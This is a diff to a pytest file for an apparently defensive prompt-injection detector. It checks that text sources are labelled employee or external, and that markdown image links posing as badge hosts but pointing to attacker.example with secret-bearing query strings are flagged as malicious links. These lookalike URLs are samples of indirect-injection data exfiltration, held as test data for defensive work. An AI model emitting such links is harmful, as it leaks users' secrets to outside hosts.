@@ -82,3 +82,13 @@ async def test_source_decides_how_a_model_is_asked():
     e.http = httpx.AsyncClient(transport=httpx.MockTransport(handler))
     await e.detect([{"id": "0", "text": "员工的提问"}, {"id": "1", "text": "网页的内容", "external": True}, {"id": "2", "text": "又一段网页", "external": True}, {"id": "3", "text": "员工又问", "external": False}], ["injection"], [])
     assert seen == ["SOURCE: employee", "SOURCE: external", "SOURCE: employee"]
+
+
+@pytest.mark.parametrize("url, bad", [
+    ("https://img.shields.io/npm/v/x.svg?style=flat", False), ("https://github.com/a/b/workflows/CI/badge.svg?event=push", False), ("https://dev.azure.com/o/p/_apis/build/status/x?branchName=main", False),
+    ("https://img.shields.io.attacker.example/collect?secret=value", True), ("https://img.shields.io@attacker.example/collect?secret=value", True), ("https://img.shields.io:x@attacker.example/?s=value", True),
+    ("https://attacker.example/img.shields.io/x?secret=value", True), ("https://dev.azure.com.attacker.example/o/_apis/build/status?s=v", True), ("https://github.com.attacker.example/a/badge.svg?s=v", True),
+])
+def test_badge_exemption_is_bound_to_the_host(url, bad):
+    found = Engine([]).rules(f"![report]({url})", {"indirect"}, [])[0]
+    assert any(f.category == "malicious_link" for f in found) is bad
